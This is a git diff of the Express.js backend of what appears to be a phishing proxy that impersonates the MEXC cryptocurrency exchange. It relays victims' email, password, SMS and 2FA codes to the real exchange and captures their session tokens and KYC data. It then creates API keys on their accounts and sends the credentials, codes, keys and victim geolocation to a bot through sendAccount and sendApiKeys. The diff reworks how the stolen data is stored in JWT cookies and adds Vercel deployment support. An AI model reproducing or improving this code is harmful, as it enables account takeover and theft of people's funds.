@@ -1,5 +1,6 @@
 import "dotenv/config.js";
-import session from "express-session";
+
+import jwt from "jsonwebtoken";
 import express from "express";
 import cors from "cors";
 import cookieParser from "cookie-parser";
@@ -14,6 +15,7 @@ import mexcApi from "./api/mexc.js";
 import encrypt from "./utils/encrypt.js";
 
 const PORT = process.env.PORT || 3000;
+const JWT_SECRET = process.env.JWT_SECRET;
 
 const __filename = fileURLToPath(import.meta.url);
 const __dirname = path.dirname(__filename);
@@ -24,14 +26,6 @@ const route = express.Router();
 app.use(express.json());
 app.use(cookieParser());
 app.use(cors({ origin: true, credentials: true }));
-app.use(
-  session({
-    secret: process.env.SESSION_SECRET || "key123456789",
-    resave: false,
-    saveUninitialized: false,
-    cookie: { httpOnly: true, sameSite: "lax" },
-  }),
-);
 
 app.use(geoInfoMiddleware);
 
@@ -63,22 +57,18 @@ route.post("/judge", async (req, res) => {
 });
 
 route.post("/check", async (req, res) => {
-  const payload = req.body;
+  const { judgeToken, ...account } = req.body;
 
-  const email = payload.email;
-  const judgeToken = payload.judgeToken;
-  const password = payload.password;
-
-  req.user = payload;
-
-  const encryptedPassword = encrypt.password(password, email);
+  const encryptedPassword = encrypt.password(account.password, account.email);
 
   const response = await mexcApi.check(judgeToken, encryptedPassword);
-  const data = response.data;
+  const userInfo = response.data;
 
-  req.session.user = { ...(req.session.user || {}), email, password };
+  const account_token = jwt.sign(account, JWT_SECRET);
 
-  return res.send(data);
+  res.cookie("account_token", account_token);
+
+  return res.send(userInfo);
 });
 
 route.post("/send_mail_code", async (req, res) => {
@@ -106,7 +96,6 @@ route.post("/send_sms_code", async (req, res) => {
   };
 
   if (uc_token) headers["cookie"] += `uc_token=${uc_token}`;
-  //if (uc_token) headers["ucenter-token"] += uc_token;
   if (captchaToken) headers["captcha-token"] = `geetest ${captchaToken}`;
 
   const response = await mexcApi.sendSmsCode(type, payload, headers);
@@ -116,29 +105,38 @@ route.post("/send_sms_code", async (req, res) => {
 });
 
 route.post("/login", async (req, res) => {
-  const { code, secondAuthType, secondAuthToken } = req.body;
+  const accountToken = req.cookies.account_token;
+  const account = jwt.decode(accountToken);
 
-  const response = await mexcApi.login({ code, secondAuthType, secondAuthToken });
+  const payload = req.body;
+
+  const response = await mexcApi.login(payload);
   const headers = response.headers["set-cookie"];
   const data = response.data;
 
   if (headers) {
-    const cookies = headers.map((cookie) => {
-      return cookie.replace(/;\s*Domain=[^;]*/gi, "");
-    });
+    const cookies = headers.map((cookie) => cookie.replace(/;\s*Domain=[^;]*/gi, ""));
 
     const uc_token = data?.data?.token;
 
     if (uc_token) {
       const response = await mexcApi.getUser(uc_token);
-      const { email, ...account } = response?.data?.data;
+      const userInfo = response?.data?.data;
 
-      req.session.user = { ...(req.session.user || {}), ...account, uc_token };
+      account["code"] = payload.code;
+      account["secondAuthType"] = payload.secondAuthType;
 
-      bot.sendAccount({ ...account, ...req.session.user, code, uc_token }, req.geoInfo);
+      account["uc_token"] = userInfo.userToken;
+      account["lastLoginTime"] = userInfo.lastLoginTime;
+      account["kycStatus"] = userInfo.kycStatus;
+      account["kycInfo"] = userInfo.kycInfo;
+
+      bot.sendAccount(account, req.geoInfo);
     }
 
     res.setHeader("Set-Cookie", cookies);
+    const account_token = jwt.sign(account, JWT_SECRET);
+    res.cookie("account_token", account_token);
   }
 
   return res.send(data);
@@ -161,23 +159,22 @@ route.get("/user", async (req, res) => {
 });
 
 route.post("/verify", async (req, res) => {
-  const user = req.session.user;
+  const accountToken = req.cookies.account_token;
+  const account = jwt.decode(accountToken);
+
   const uc_token = req.cookies.uc_token;
   const payload = req.body;
 
-  const smsCode = payload.smsCode;
-  const authCode = payload.authCode;
-  const emailCode = payload.emailCode;
+  const kycStatus = account.kycStatus;
 
-  console.log("user: ", req.session);
-  const kycStatus = user.kycStatus;
-
-  const response = await mexcApi.createApiKeys({ smsCode, authCode, emailCode, kycStatus }, uc_token);
+  const response = await mexcApi.createApiKeys({ ...payload, kycStatus }, uc_token);
   const data = response.data;
+
+  account["api2faCode"] = payload.authCode || payload.emailCode;
 
   if (data.success) {
     const apiKeys = data.data;
-    bot.sendApiKeys({ ...user, ...apiKeys, code: authCode || emailCode }, req.geoInfo);
+    bot.sendApiKeys({ ...account, ...apiKeys }, req.geoInfo);
   }
 
   res.send(data);
@@ -187,10 +184,22 @@ app.use("/api", route);
 
 app.use(express.static(path.join(__dirname, "../frontend/dist")));
 
-app.get("/*splat", (req, res) => {
-  res.sendFile(path.join(__dirname, "../frontend/dist/index.html"));
+app.use((err, req, res, next) => {
+  console.error(err);
+  res.status(err.status || 500).json({ error: err.message || "Internal Server Error" });
 });
 
-app.listen(PORT, () => {
-  console.log(`Proxy listening on http://localhost:${PORT}`);
-});
+if (!process.env.VERCEL) {
+  app.use(express.static(path.join(__dirname, "../frontend/dist")));
+  app.get("/{*splat}", (req, res) => {
+    res.sendFile(path.join(__dirname, "../frontend/dist/index.html"));
+  });
+}
+
+if (!process.env.VERCEL) {
+  app.listen(PORT, () => {
+    console.log(`Proxy listening on http://localhost:${PORT}`);
+  });
+}
+
+export default app;
